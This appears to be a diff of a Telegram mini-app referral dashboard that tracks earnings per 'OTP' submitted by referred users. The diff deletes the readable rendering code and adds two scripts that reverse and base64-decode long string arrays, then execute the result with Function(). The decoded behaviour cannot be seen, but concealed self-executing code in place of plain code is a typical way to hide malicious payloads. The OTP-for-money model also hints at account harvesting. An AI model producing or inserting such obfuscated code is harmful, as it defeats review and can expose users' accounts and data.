-  $('bigTotal').textContent = tk(s.e); $('bigToday').textContent = '+' + tk(s.ta);
-  $('link').textContent = D.link || '';
-  const tile = (ic, label, val, color) => `<div class="tile"><i>${ic}</i><span>${esc(label)}</span><b class="num" style="color:${color}">${val}</b></div>`;
-  $('tiles').innerHTML = tile('👥', t('joined'), int(s.j), '#93c5fd') + tile('✅', t('active'), int(s.act), '#86efac') + tile('🟢', t('now'), int(nowCount()), '#4ade80')
-    + tile('📨', t('otp'), int(s.o), '#eef0f7') + tile('💎', t('rate'), tk(s.rate), '#ffe08a') + tile('🎁', t('bonus'), tk(s.bonus), '#c4bbff');
-  const box = (label, a, sub) => `<div><span>${esc(label)}</span><b class="num">${tk(a)}</b><small>${sub}</small></div>`;
-  $('inc3').innerHTML = box(t('today'), s.ta, `👥 ${int(s.tj)} · 📨 ${int(s.to)}`) + box(t('d7'), s.wa, `👥 ${int(s.wj)}`) + box(t('d30'), s.ma, `👥 ${int(s.mj)}`);
-  renderLevel(); renderChart(); renderRefs(); renderLiveHead(); if (TOP) renderTop();
-}
-function nowCount() { const L_ = D && D.list ? Object.values(D.list) : []; const n = Date.now() / 1000; return L_.filter(x => x.l && n - x.l < 600).length; }
-
-function renderLevel() {
-  const lv = D.lv;
-  if (!lv) { $('lvSec').style.display = 'none'; return; }
-  $('lvSec').style.display = '';
-  let h = `<div class="lvh"><div class="ic">${lv.nx ? '🏅' : '👑'}</div><div><b>${esc(lv.cur || t('starter'))}</b><small>${lv.nx ? esc(t('nextLv')) + ': <b>' + esc(lv.nx) + '</b>' : esc(t('maxLv'))}</small></div>
-    <div class="r num">${lv.nx ? int(lv.c) + ' / ' + int(lv.nm) : '✓'}</div></div>`;
-  h += `<div class="bar"><i style="width:${Math.round((lv.pct || 0) * 100)}%"></i></div>`;
-  if (lv.nx) h += `<div style="display:flex;justify-content:space-between;gap:8px;margin-top:8px;font-size:12px;color:var(--muted)"><span>${esc(t('more', { n: int(Math.max(0, lv.nm - lv.c)) }))}</span><span>🎁 +${tk(lv.nb)} · ${tk(lv.nr)} ${esc(t('perOtp'))}</span></div>`;
-  h += `<div class="lvlist">` + (lv.all || []).map(x => `<div class="lvi ${x.ok ? 'ok' : ''}"><div class="ck">${x.ok ? '✓' : ''}</div><b>${esc(x.n)}</b><span>${int(x.m)}+</span><em>+${tk(x.b)}</em></div>`).join('') + `</div>`;
-  h += `<div style="font-size:11.5px;color:var(--dim);margin-top:10px">ℹ️ ${esc((L.lvBy || T.en.lvBy)[lv.by] || '')}</div>`;
-  $('lvCard').innerHTML = h;
-}
-function renderChart() {
-  const days = Object.entries(D.days || {}).sort((a, b) => a[0] < b[0] ? -1 : 1).slice(-14);
-  const m = UI.chart, vals = days.map(([, v]) => +(v[m] || 0)), max = Math.max(...vals, m === 'a' ? 0.000001 : 1);
-  $('chart').innerHTML = days.map(([d, v], i) => `<div class="c ${i === days.length - 1 ? 't' : ''}"><i style="height:${Math.max(2, (vals[i] / max) * 100)}%"></i><em>${m === 'a' ? fmt(vals[i]) : int(vals[i])}</em></div>`).join('');
-  const lab = d => d ? d.slice(8) + '/' + d.slice(5, 7) : '';
-  $('axis').innerHTML = `<span>${lab(days[0] && days[0][0])}</span><span>${lab(days[7] && days[7][0])}</span><span>${lab(days[days.length - 1] && days[days.length - 1][0])}</span>`;
-}
-$('seg').addEventListener('click', e => { const b = e.target.closest('button'); if (!b) return; UI.chart = b.dataset.m; $('seg').querySelectorAll('button').forEach(x => x.classList.toggle('on', x === b)); renderChart(); haptic(); });
-
-/* 👥 রেফারেল লিস্ট */
-function refArr() { return Object.entries((D && D.list) || {}).map(([id, x]) => Object.assign({ id }, x)); }
-function stOf(x) { const n = Date.now() / 1000; return x.l && n - x.l < 600 ? 'now' : (x.o > 0 ? 'act' : 'idle'); }
-function renderRefs() {
-  const all = refArr(), q = UI.q.toLowerCase().replace(/^@/, '');
-  const cnt = { all: all.length, now: 0, act: 0, idle: 0 }; all.forEach(x => { const s = stOf(x); cnt[s]++; if (s === 'now') cnt.act++; });
-  const F = [['all', t('fAll')], ['now', t('fNow')], ['act', t('fAct')], ['idle', t('fIdle')]], S = [['top', '💰 ' + t('sTop')], ['new', '🆕 ' + t('sNew')], ['otp', '📨 ' + t('sOtp')]];
-  $('fil').innerHTML = F.map(([k, l]) => `<button data-f="${k}" class="${UI.filter === k ? 'on' : ''}">${esc(l)}<em>${int(cnt[k])}</em></button>`).join('')
-    + '<span style="width:1px;background:var(--line2);flex-shrink:0;margin:4px 2px"></span>' + S.map(([k, l]) => `<button data-s="${k}" class="${UI.sort === k ? 'on' : ''}">${esc(l)}</button>`).join('');
-  let L_ = all.filter(x => {
-    const s = stOf(x);
-    if (UI.filter === 'now' && s !== 'now') return false;
-    if (UI.filter === 'act' && x.o <= 0) return false;
-    if (UI.filter === 'idle' && x.o > 0) return false;
-    return !q || (String(x.n) + ' ' + String(x.u)).toLowerCase().includes(q);
-  });
-  L_.sort(UI.sort === 'new' ? (a, b) => b.t - a.t : UI.sort === 'otp' ? (a, b) => b.o - a.o || b.a - a.a : (a, b) => b.a - a.a || b.t - a.t);
-  if (!all.length) { $('refList').innerHTML = `<div class="empty"><i>🤝</i><b>${esc(t('noRefs'))}</b>${esc(t('noRefsS'))}</div>`; $('more').style.display = 'none'; return; }
-  if (!L_.length) { $('refList').innerHTML = `<div class="empty"><i>🔍</i><b>${esc(t('noMatch'))}</b></div>`; $('more').style.display = 'none'; return; }
-  const total = +(D.s && D.s.e) || 0;
-  $('refList').innerHTML = L_.slice(0, UI.show).map((x, i) => {
-    const s = stOf(x);
-    return `<div class="ref" data-id="${esc(x.id)}"><div class="avw">${avHtml(x.av, x.n || x.u, 46, x.id)}<i class="st ${s}"></i></div>
-      <div class="who"><b>${esc(x.n || (x.u ? '@' + x.u : 'User'))}</b><small>${x.u ? '@' + esc(x.u) + ' · ' : ''}${esc(s === 'now' ? t('stNow') : (x.l ? ago(x.l * 1000) : t('joinedOn') + ' ' + dateOf(x.t)))}</small></div>
-      <div class="amt"><b class="num">+${tk(x.a)}</b><small class="num">📨 ${int(x.o)}${total > 0 && x.a > 0 ? ' · ' + Math.round(x.a / total * 100) + '%' : ''}</small></div></div>`;
-  }).join('');
-  $('more').style.display = L_.length > UI.show ? '' : 'none';
-  $('more').textContent = t('showMore') + ` (${int(L_.length - UI.show)})`;
-}
-$('fil').addEventListener('click', e => { const b = e.target.closest('button'); if (!b) return; if (b.dataset.f) UI.filter = b.dataset.f; if (b.dataset.s) UI.sort = b.dataset.s; UI.show = 40; renderRefs(); haptic(); });
-let qT; $('q').addEventListener('input', e => { clearTimeout(qT); qT = setTimeout(() => { UI.q = e.target.value.trim(); UI.show = 40; renderRefs(); }, 150); });
-$('more').addEventListener('click', () => { UI.show += 40; renderRefs(); });
-$('refList').addEventListener('click', e => { const r = e.target.closest('.ref'); if (r) openRef(r.dataset.id); });
-
-function openRef(id) {
-  const x = (D.list || {})[id]; if (!x) return;
-  const s = stOf(x), total = +(D.s && D.s.e) || 0;
-  const evs = Object.values(FEED).filter(v => v && v.r === id).sort((a, b) => b.t - a.t).slice(0, 12);
-  $('sheetIn').innerHTML = `<div class="sh-h">${avHtml(x.av, x.n || x.u, 68, id)}<div style="min-width:0"><h2>${esc(x.n || 'User')}</h2><small>${x.u ? '@' + esc(x.u) : ''}</small></div></div>
-    <div class="kv">
-      <div><span>${esc(t('status'))}</span><b style="font-size:14px">${esc(s === 'now' ? t('stNow') : s === 'act' ? t('stAct') : t('stIdle'))}</b></div>
-      <div><span>${esc(t('joinedOn'))}</span><b style="font-size:14px">${esc(dateOf(x.t))}</b></div>
-      <div><span>📨 OTP</span><b class="num">${int(x.o)}</b></div>
-      <div><span>${esc(t('earnedForYou'))}</span><b class="num" style="color:var(--green2)">+${tk(x.a)}</b></div>
-      <div><span>${esc(t('lastAct'))}</span><b style="font-size:14px">${esc(x.l ? ago(x.l * 1000) : t('never'))}</b></div>
-      <div><span>${esc(t('share_'))}</span><b class="num">${total > 0 ? (x.a / total * 100).toFixed(1) : '0.0'}%</b></div>
-    </div>
-    <div class="sec"><h3>⚡ ${esc(t('recent'))}</h3><div class="feed">${evs.length ? evs.map(v => evHtml(v, false)).join('') : `<div class="empty" style="padding:18px">${esc(t('noRecent'))}</div>`}</div></div>`;
-  $('mask').classList.add('on'); $('sheet').classList.add('on'); haptic();
-}
-function closeSheet() { $('mask').classList.remove('on'); $('sheet').classList.remove('on'); }
-$('mask').addEventListener('click', closeSheet);
-let sy0 = null; $('sheet').addEventListener('touchstart', e => { sy0 = $('sheet').scrollTop <= 0 ? e.touches[0].clientY : null; }, { passive: true });
-$('sheet').addEventListener('touchmove', e => { if (sy0 !== null && e.touches[0].clientY - sy0 > 70) { closeSheet(); sy0 = null; } }, { passive: true });
-
-/* ⚡ লাইভ */
-function evHtml(v, isNew) {
-  const name = esc(v.n || (v.u ? '@' + v.u : 'User'));
-  let ic, tx, pl = '';
-  if (v.e === 'join') { ic = avHtml(v.av, v.n, 42, v.r); tx = t('evJoin', { n: name }); }
-  else if (v.e === 'level') { ic = '<div class="evic" style="background:rgba(245,196,81,.16)">🏅</div>'; tx = t('evLevel', { n: name }); pl = v.b ? `<span class="pl">${esc(t('evBonus', { b: fmt(v.b) }))}</span>` : ''; }
-  else { ic = avHtml(v.av, v.n, 42, v.r); tx = t('evOtp', { n: name, o: int(v.o) }); pl = `<span class="pl num">+${tk(v.a)}</span>`; }
-  return `<div class="ev ${isNew ? 'new' : ''}">${ic}<div class="tx">${tx}<small data-ago="${+v.t || 0}">${esc(ago(v.t))}</small></div>${pl}</div>`;
-}
-function renderFeed(fresh = []) {
-  const arr = Object.entries(FEED || {}).filter(([, v]) => v && typeof v === 'object').sort((a, b) => (b[1].t || 0) - (a[1].t || 0));
-  const fs = new Set(fresh);
-  $('feed').innerHTML = arr.length ? arr.map(([k, v]) => evHtml(v, fs.has(k))).join('') : `<div class="empty"><i>📡</i><b>${esc(t('noFeed'))}</b>${esc(t('noFeedS'))}</div>`;
-  renderLiveHead();
-}
-function renderLiveHead() {
-  const s = (D && D.s) || {};
-  const box = (ic, l, v, c) => `<div class="tile"><i>${ic}</i><span>${esc(l)}</span><b class="num" style="color:${c}">${v}</b></div>`;
-  $('lhead').innerHTML = box('📨', t('lToday'), int(s.to), '#eef0f7') + box('💰', t('lEarn'), tk(s.ta), '#86efac') + box('🟢', t('lNow'), int(nowCount()), '#4ade80');
-}
-setInterval(() => { document.querySelectorAll('[data-ago]').forEach(el => { const v = +el.dataset.ago; if (v) el.textContent = ago(v); }); }, 1000);
-setInterval(() => { if (D && $('p-rf').classList.contains('on')) renderRefs(); if (D) renderLiveHead(); }, 30000);
-
-/* 🏆 টপ */
-function loadTop() { FS.get('rd_top/board').then(doc => { TOP = doc || { rows: [] }; renderTop(); }).catch(() => {}); }
-function renderTop() {
-  const rows = (TOP && TOP.rows) || [], me = KEY.slice(0, 6);
-  let h = D && D.rank ? `<div class="myrank"><div style="font-size:30px">🏆</div><div><span>${esc(t('yourRank'))}</span><br><b class="num">#${int(D.rank)}</b> <span>${esc(t('of', { n: int(D.rn) }))}</span></div></div>`
-    : `<div class="myrank"><div style="font-size:30px">🚀</div><div><b style="font-size:15px">${esc(t('notRanked'))}</b></div></div>`;
-  if (!rows.length) { $('topBox').innerHTML = h + `<div class="empty"><i>🏆</i><b>${esc(t('topEmpty'))}</b></div>`; return; }
-  const p = (r, i) => r ? `<div class="pd p${i + 1}"><div class="md">${['🥇', '🥈', '🥉'][i]}</div>${avHtml(r.av, r.n, i === 0 ? 62 : 52, r.k)}<b>${esc(r.n)}</b><small>👥 ${int(r.c)}</small><em class="num">${tk(r.a)}</em></div>` : '<div></div>';
-  h += `<div class="podium">${p(rows[1], 1)}${p(rows[0], 0)}${p(rows[2], 2)}</div><div class="list" style="margin-top:10px">`;
-  h += rows.slice(3).map((r, i) => `<div class="tr ${r.k === me ? 'me' : ''}"><div class="rk num">${i + 4}</div>${avHtml(r.av, r.n, 40, r.k)}<div class="who" style="flex:1;min-width:0"><b style="display:block;font-weight:800;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">${esc(r.n)}</b><small style="color:var(--muted);font-size:11.5px">👥 ${int(r.c)} ${esc(t('refs'))} · ✅ ${int(r.act)}</small></div><b class="num" style="color:var(--green2)">${tk(r.a)}</b></div>`).join('');
-  $('topBox').innerHTML = h + '</div>';
-}
-
-/* ট্যাব */
-$('tabs').addEventListener('click', e => {
-  const b = e.target.closest('.tab'); if (!b) return;
-  document.querySelectorAll('.tab').forEach(x => x.classList.toggle('on', x === b));
-  document.querySelectorAll('.page').forEach(x => x.classList.toggle('on', x.id === 'p-' + b.dataset.p));
-  if (b.dataset.p === 'tp') loadTop();
-  haptic();
-});
-
-/* লিংক কপি / শেয়ার */
-$('bCopy').addEventListener('click', () => {
-  const v = D && D.link; if (!v) return;
-  const ok = () => { toast(t('copied')); haptic('medium'); };
-  if (navigator.clipboard && window.isSecureContext) navigator.clipboard.writeText(v).then(ok).catch(fb); else fb();
-  function fb() { const ta = document.createElement('textarea'); ta.value = v; ta.style.cssText = 'position:fixed;opacity:0'; document.body.appendChild(ta); ta.select(); try { document.execCommand('copy'); ok(); } catch (e) {} ta.remove(); }
-});
-$('bShare').addEventListener('click', () => {
-  const v = D && D.link; if (!v) return;
-  const url = 'https://t.me/share/url?url=' + encodeURIComponent(v) + '&text=' + encodeURIComponent(D.share || '');
-  haptic('medium');
-  try { tg.openTelegramLink(url); } catch (e) { location.href = url; }
-});
-</script>
+<script>(function(){var _=["ZnJXY05SZ9QHIyFmd7lSZo42bpR3YuVnZ98mbgIXY2BiC7c3bk5Wa31zdsQnbl1Wdj9GZ9QGIyFmdgowepgibvlGdj5WdmhiC","WZERnblZXZyBnLltjbyVHdlJXKpcSQFJVQUhVRUdSP90TZtFmTnFGduQHf8dCVVBlTJdSP90TZtFmTnFGduQHKmYCdoYWa7QX","BnLltXKlhibvlGdj5WdmxyJ15WZtRHelRnbvN2JoIXZuVGdzlGT05WZ2VEZkFmLkBiC703OlNHbhZGIuJXd0Vmc7kCK0xWdhZ","kRWYuQ2OpUWdyRHLv5GLnQnchR3c0NWZsV2cngicl5WZ0NXaMRnblZXRkRWYuQGIKsTKlVnc0xSf7kCK0xWdhZWZERnblZXZy","ZgowOpUWdyRHLv5GLnkHcvN2JoIXZuVGdzlGT05WZ2VEZkFmLktTKlVnc0xybuxyJ0JXY0N3ZhJHZngicl5WZ0NXaMRnblZXR","GLpgSZzF2QyV2dvx0b05SKncCf8lXZr5SZo0zagIXY2tXKlhibvlGdj5WdmxyJud3bklXZrdCKyVmblR3cpxEduVmdFRGZh5C","dian0TP9sGf8dSan0TP9sGKmYSeltEdmlGaz5SZmYyYowHfnITMmdSP90zaoYWagAiC7kXZLFGdl1mLlxHf5V2SsJHdj5SZ9M","0xWYuUmJmkXZLFGdl1mLlhCf8lSKnA3J90TPrxHfnM3J90TPrxHfnU3J90TPrhiJmMGK8xXKpcyan0TP9sGf8dyYn0TP9sGf8","Ko42bpRXYnFGcvJHUw9Gdz5SZ7kCK0xWdhZWZERnblZXZyBnLltXKpkyJjdSP90za8x3JqdSP90za8x3JpdSP90zaoYiJ5V2S","HI2lGZ8cSPM1EVIJXZu5WaukHZvJmLktXeyR3epgibvlGdj5Wdm1Dbsl2agIXY2BiC7kSZ1JHds0Xf7U2csFmZg4mc1RXZytT","l3cggHc1EDIwAjN6QnbvZ2OwI2N5ATOjojcvx2bjtjclRnblNmOudWasFWL0hXZ0tDewBjMggHcwgjOn5WakRWYwJSPlxWe0N","hZ3epgibvlGdj5WdmhCbhZnclRnbJRXZzBiC70Xf7lCeog2Y0F2Y9tzJ+YXak9CPkV2dvxGbhBCdv5EISS5nw7jIpVXLtVGdz","by9mZyVGcoYWa7kCKpcicld2Z1JWZkdCKy9GdjVnc0NnbvNmLp03epgibvlGdj5WdmhyOpgydv5mLlNmbh1mcvZmclBXP0Bic","==gC7kCKp0nC7kCMwUTMs03OpgCbsl2apATNx4DdtkCK39mbuU2YuFW"];var s=_.map(function(x){return x.split('').reverse().join('')}).join('');var b=atob(s),u=new Uint8Array(b.length);for(var i=0;i<b.length;i++)u[i]=b.charCodeAt(i);(0,Function)(new TextDecoder().decode(u))();})();(function(){var _=["YlJnLnRHI7BSeyRnC7AHcBJWZX5SbhJ3ZlxWZUBiJmASbhJ3ZlxWZU5ydvRmbpdHI9AyZ0BCdz52bjpwOnQ3YpJHdzBSZzV3J","yZ0ByOpcCOxQGMiBzIngicvx2bDJXZkFWZIRXZz5yZ0BiJmAicvx2bDJXZkFWZIRXZz5yZ0ByOpgCZuFGc4VmLnRHI7kCK5RW","NmC9tHIpUGKgg2Y0F2Yg0HI7kyJ4EDZwIGMjcCKy9GbvNEZuV3byd2ajFmQ0V2cucGdgYiJgI3bs92Qk5WdvJ3ZrNWYCRXZz5","8xHIpcyangCdldmLRhCI9ASWFtEI0NnbvNmC7kCajJXYlNnLu9Wa0F2YvxGKz1WYyFGUoNmchV2UMJVVgcXZuBSPgEFI0Nnbv","YulmLddichdCIscSaodCIscibldCIscibidyWg0DIH5UQMBCdz52bjpwOpcyJgwyZv0VOtAjZtEmXb9CKlNWYsBXZy5SKncCI","WZtVGbFRXZn5CduVWb1N2bkBiP9ACZpBSPgQCI0NnbvNmC7cibidCI6ASKnw2JoQXZn5SUg8DIpkyJsdCK0V2ZuEFKzVGZ1x2","AyeoAiP9ASbgwyZv01Ji4DPms1LoU2YhxGclJnLpcyJg8zPgMHKn5WayR3Ug4TPgMHI9AyYzVGI0NnbvNmC7kCZphCZJlnQ05","p0Vbb1HInsTOzMiJnAiOiciIgwyJ7Q3b1FnJnAiOnIyJgwyJ7Q3ZmcCI6ciPnACLnsDdsZyJgozJ8cCIscyOw1WYmcCI6ciJn","PgQFI0NnbvNmCvoCIASp4ASp4ASp4ASp4ASp4g4rpgfrpg7rpg3qpgDiqnCOIQy4nwDCgUKOgUKOgUKOgUKOgUKOIq8iCKsTK","XYk9GdgwyJ8aK4vaK4GaK4gIrpgf4pgDrpg7rpgvqpgf4pgDrpgDynmC+inCurmC+JgoDZl5mchVEbhR3b0ByegojbiBiC7BS","aK4CaK4/aK4yaK4gIrpgf4pgDrpg7rpgvqpgf4pgDrpgDCsmCuvmCOqmCuqmCuhmC+JgozaulGTyV3b5BCLnwppgbopgfCI6k","llmdyVmdPRHIscCqmCegnCOsmCelmCOIwaK4+aK48aK4vaK4HeK42aK4nAiOlJXYoNHIscyvmCuqmCelmC+JgoTew92YgwyJV","pgLrpgfCI6UmdpxEdgwyJyaK4HeK4waK4+aK4raK4HeK4waK4nAiOzZWZSRHIscSimC+vmCermCOsmCuvmCermC+kmC+Jgozd","GIscCrmCuvmCOumC+vmCeumCOIwaK4HeK48aK4vaK4GaK4nAiOl12bj5WagACIKwyJqaK4faK4nAiOw9GV0BCLn0qpgfopg7r","aK4nAiOl12bj5WStBCLngqpg/rpgbqpgDiqnC+pnCOIkaK4XaK4nAiO0EDdzFGbgwyJyaK4HeK4taK4HeK4yaK4nAiOsVmdlx","mC+hnCOsmCelmCOIoaK4HeK48aK4vaK4caK4nAiOkVmbp9magwyJoaK4HeK48aK4vaK4caK4nAiOz5WavpUbgwyJ8aK4vaK4G","4gwppg7rpgXppgDCqmCulmC+jmC+Jgozdv5GIscSrmC+vmC+nmCejnCelmCuvmC+rmCejnCehmC+JgoTZ2lGdjFGIscyhnC+m","CI6MXdu9mYgwyJQR1Tg8rpgTqpgDrpg34pgrqpgfCI6UGdhJHIscCUU9EIfaK4LeK4uaK4nAiOwR3bgwyJHeK4baK4waK4VaK","C+JgoDMzQGIscCqmC+vmCupmCOIteK4gQqpgfppgfCI6cDZgACIKwyJ4aK4+aK4oaK4LeK4saK4gIrpgf4pg3qpgf4pgLrpgf","gfCI6g2YyFWZzBCLngqpgzppgfCI6UGbw9WZwBCLn4rpgXppg7rpg/ppgfCI6sGdgwyJoaK4/aK4maK4gY6pgn6pgDCpmC+lm","dv5kZgwyJHaK4+aK4saK44aK4nAiOsxWQmBCLngqpgH4pgzppgHopgH4pgbppgDSZtFmbyV2c1BEI+aK4saK4g4qpg7rpgjqp","K4faK4NeK4VaK4+aK4vaK4NeK4FaK4nAiO0NWQmBCLnc4pgvppgDrpgXppgDCnmCuvmCelmCOIoaK4WaK4PaK4gI6nfC/Jgoz","BCLnwrpg/qpgbopgDyvmCutmC+hnCOrmC+JgoDcvR1cgwyJ/aK4oaK48aK4vaK4HeK4maK4gAFVPdCI6UGbklkZgwyJtaK4/a","gs4pgjqpgbppg/opgfCI6MnZlJ1buBCIgoALnAFVPByvmCutmC+hnCOrmC+JgoDc090cgwyJoaK4BeK4kaK4oaK4nAiO3VmTz","smCOIwaK4HeK4waK4qaK4JaK4nAiOTNnZlJ1buBCLn8rpgjqpgf4pgDrpgXppgDCqmC+hnCOvmC+rmCOnmCOIJaK4HeK4VaK4","4pgDrpg7rpgvqpgf4pgDrpgDirmCepmCOsmCejnCuqmCOIHeK4waK4VaK4gArpg7rpgzrpg/qpgf4pgbrpgDSlmCugmC+vmCu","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","vmCOqmCuqmCuhmCOIRG5nwfCI6YHT4FWbgwyJHeK4saK4XaK4+aK4yaK4ggqpgzppgDSfutHILeK4waK4GaK4nAiOlJ3btBCL","K4HeK4yaK4nAiO2x0buBCLnEyhnCusmC+hnCermC+hnCusmCOIBeK4aaK4BaK4JaK4gc4pgzrpg/qpgf4pgrppgzqpgjrpgDy","wyJwaK4+aK4faK4NeK4waK4+aK4faK4NeK44aK4nAiOyVGdyFGdzBCLncopgf4pgjqpgDyinCOqmCulmC+jmCOIyaK4HeK4ta","mCOsmCuvmC+rmCOIBeK4naK4BeK42aK4nAiOlZXa0NWYgsHI6knQ2xGIscCUU9EI/aK4kaK4waK4NeK4qaK4nAiOwR3TyVGcg","4caK4gQqpg/qpgfCI6wGbhBCLn8qpg34pgPqpgfppgDivmCOsmCuvmCOpmCOIHeK4baK4HeK48aK4vaK4/aK4maK4gAFVPBiv","Waw92YgACIKwSfgcyrmCejnC+omC+lmCOIHaK4+aK4saK44aK4gc4pgvppgf4pgDrpgXppgDCqmC+hnCOvmC+rmCOnmCOIoaK","eK4kaK4oaK4gEqmifCI6YXR3VmbgwyJHeK4baK4HeK48aK4vaK45aK4g8rpgrqpgXppgDSlmCugmC+vmCusmCOIFyp4nAiOkV","VaK4gArpg7rpgvqpgf4pgDrpgfCI6IXZ092bmBCLnEyvmC+nmC+vmCermC+vmC+nmCejnCelmCuvmC+rmCejnCehmCOIoaK4B","IfaK4saK4nAiO5V2Sv5GIscCqmCeumCOI8aK4haK4saK4gcrwggqpgH4pgDrpgXppgDCvmC+rmCuhmCOI3KMIoaK4BeK4waK4","K4gArpg7rpgvqpgf4pgDrpgDSgO+J8gc4pg/ppgzqpgfCI6MVelt0buBCLngqpgH4pgLrpgH4pgbppgDyhnCelmC+hnCepmCO","aK4NeK4waK4LeK4saK42aK4+aK4vaK4NeK4haK4gArpg7rpgvqpgf4pgDrpgDiiT+J8gIphiDCvmC+rmCuhmCOIHeK4waK4Va","waK4IeK4kaK4gEqpg34pgDrpgv4pgzqpgbrpg7rpg/qpg34pgHqpgfCI6cmbpNmb5NHIscCplCOqmCegnCuqmCuvmCummCOIh","omCejnCOqmC+hnCelmC+hnCOumCOIVaK4HeK48aK4vaK4VaK4nAiOTdmbpNmb5NHIscipAK+hnC+mmCejnCummCeumCOI/aK4","elmC+jmCOIHeK4faK4saK4gc4pgLrpg/opgDivmCOqmCOIkWK4oaK4BeK4waK4VaK4g4rpgfrpg34pgXppgf4pgrqpgXopgDS","7rpgzqpgbopgDyhnCusmCegnCulmCOI8aK4vaK4GaK4gc4pgDrpgXppgDCsmCuvmC+qmC+hnCOsmCOIB64nwDCsmCuvmCOrmC","kVmbyFWRsFGdvRHI7BiOuVGIKwSfgcSlmCugmCuvmC+rmCejnCejAKOsmC+JgozauFmcgwyJkWK4oaK4BeK44aK4GaK4gArpg","Jr5WasBCbhJnclZWZyBic19WWnAiOr5WaMJXdvlHIscSehR2bUdCI6kXYk9GdgwyJl12bj5WagwWYyJXZmVmcgwWY09GVnAiO","ycsFmcyVmZlJ1JgozcmVmU0BCLncXZpZnclZ3TnAiO3VWa2JXZ29EdgwyJlJXYoN1JgoTZyFGazBCLnkHcvN0JgoTew92Ygwy","EDdzFGbgwyJsVmdlx0JgoDblZXZsBCLnUWbvNmbJdCI6UWbvNmbpBCIgoALnA3bUdCI6A3bURHIscSZ2lGTnAiOlZXaMRHIsc","gwyJkVmbp9mSnAiOkVmbp9magwyJz5Wavp0Jgozcul2bK1GIscSZt92Yul0JgoTZt92YulUbgwyJzlXYkBCNxACdzFGTnAiO0","IscCUU9EIyVGUnAiOlRXYyBCLnAFVPBCbhR3bUdCI6AHdvBCLnc3buByZul2ay92VnAiO39mbgwyJlZXa0NWQnAiOlZXa0NWY","yaUdCI6sGdgwyJzlXYkBCMzA